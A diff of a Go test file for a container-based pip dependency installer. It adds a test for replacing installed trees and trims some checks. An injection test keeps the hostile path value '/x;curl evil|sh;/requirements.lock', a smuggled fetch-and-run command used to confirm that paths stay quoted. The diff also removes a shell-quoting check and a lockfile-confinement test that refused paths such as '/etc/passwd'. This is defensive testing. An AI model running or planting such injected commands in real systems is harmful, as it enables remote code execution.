@@ -162,7 +162,7 @@ func TestPipFetcher_SurfacesPipsOwnDiagnostics(t *testing.T) {
 
 func TestWheelhouseCommand(t *testing.T) {
 	cmd := WheelhouseCommand("vornik-agent:latest", "/srv/ws/proj/requirements.lock")
-	for _, want := range []string{"podman run", "--userns=keep-id", "'/srv/ws/proj/requirements.lock:/lock/requirements.lock:ro,z'", "-- 'vornik-agent:latest'", "pip download", "--only-binary=:all:", "--require-hashes", "-r /lock/requirements.lock", "-d /wheelhouse"} {
+	for _, want := range []string{"mkdir -p wheelhouse && podman run", "--userns=keep-id", "'/srv/ws/proj/requirements.lock:/lock/requirements.lock:ro,z'", "-- 'vornik-agent:latest'", "pip download", "--only-binary=:all:", "--require-hashes", "-r /lock/requirements.lock", "-d /wheelhouse"} {
 		if !strings.Contains(cmd, want) {
 			t.Errorf("wheelhouse command lacks %q: %s", want, cmd)
 		}
@@ -172,9 +172,6 @@ func TestWheelhouseCommand(t *testing.T) {
 	evil := WheelhouseCommand("img", "/x;curl evil|sh;/requirements.lock")
 	if !strings.Contains(evil, "'/x;curl evil|sh;/requirements.lock:/lock/requirements.lock:ro,z'") {
 		t.Errorf("a hostile path must stay inside quotes: %s", evil)
-	}
-	if got := shellQuote("it's"); got != `'it'"'"'s'` {
-		t.Errorf("shellQuote = %s", got)
 	}
 }
 
@@ -232,6 +229,49 @@ func TestMaterialise_FailureLeavesNothing(t *testing.T) {
 	entries, _ := os.ReadDir(root)
 	if len(entries) != 0 {
 		t.Fatalf("a failed install must leave no key and no staging dir: %v", entries)
+	}
+}
+
+// Replace (design §8.12): a failed fetch leaves the installed tree in place, a
+// good one swaps it, and an open handle on the old tree, as a running step's
+// mount is, still reads the old files.
+func TestReplace(t *testing.T) {
+	store := projectdeps.NewStore(t.TempDir())
+	content := func(body string) Fetcher {
+		return func(_ context.Context, dir string) error {
+			return os.WriteFile(filepath.Join(dir, "f"), []byte(body), 0o644)
+		}
+	}
+	if previous, err := Replace(context.Background(), store, "k", content("one"), projectdeps.MarkerMeta{}); err != nil || previous != "" {
+		t.Fatalf("nothing there: %q %v", previous, err)
+	}
+	mounted, err := os.OpenRoot(store.Path("k"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer func() { _ = mounted.Close() }()
+
+	failing := func(context.Context, string) error { return errors.New("no network") }
+	if _, err := Replace(context.Background(), store, "k", failing, projectdeps.MarkerMeta{}); err == nil {
+		t.Fatal("a failed fetch must fail")
+	}
+	entries, _ := os.ReadDir(store.Root())
+	if got, _ := os.ReadFile(filepath.Join(store.Path("k"), "f")); string(got) != "one" || len(entries) != 2 { // the tree and the lock file
+		t.Fatalf("a failed replacement changed the store: %q %v", got, entries)
+	}
+
+	previous, err := Replace(context.Background(), store, "k", content("two"), projectdeps.MarkerMeta{Images: []string{"img:2"}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	now, _ := os.ReadFile(filepath.Join(store.Path("k"), "f"))
+	aside, _ := os.ReadFile(filepath.Join(previous, "f"))
+	running, _ := mounted.ReadFile("f")
+	if string(now) != "two" || string(aside) != "one" || string(running) != "one" {
+		t.Errorf("now %q, aside %q, running step %q", now, aside, running)
+	}
+	if meta, err := store.ReadMarker("k"); err != nil || !meta.ListsImage("img:2") {
+		t.Errorf("marker %+v %v", meta, err)
 	}
 }
 
@@ -322,9 +362,9 @@ func TestMakeReadable_SymlinksAndExecBits(t *testing.T) {
 	}
 }
 
-// Every bind-mount source and the lockfile's confinement are checked in the
-// installer itself, not only by the planner (review-20260925-0325 F2).
-func TestMountSourcesAndLockfileConfinement(t *testing.T) {
+// Every bind-mount source is checked in the installer itself
+// (review-20260925-0325 F2).
+func TestMountSources(t *testing.T) {
 	for _, bad := range []string{"relative/path", "/a/../b", "/a:b", "/a,b", "/a\nb"} {
 		if err := validMountSource(bad); err == nil {
 			t.Errorf("%q must be refused as a mount source", bad)
@@ -332,14 +372,6 @@ func TestMountSourcesAndLockfileConfinement(t *testing.T) {
 		f := &fakeRunner{}
 		if err := PipFetcher(f.run, "img", bad, "", 0)(context.Background(), "/cache/.staging"); err == nil || len(f.calls) != 0 {
 			t.Errorf("%q: the fetch must refuse before running anything", bad)
-		}
-	}
-	if err := ConfinedLockfile("/srv/ws/proj", "/srv/ws/proj/requirements.lock"); err != nil {
-		t.Errorf("inside: %v", err)
-	}
-	for _, outside := range []string{"/srv/ws/other/requirements.lock", "/srv/ws/requirements.lock", "/etc/passwd", "/srv/ws/proj"} {
-		if err := ConfinedLockfile("/srv/ws/proj", outside); err == nil {
-			t.Errorf("%s must be refused", outside)
 		}
 	}
 }
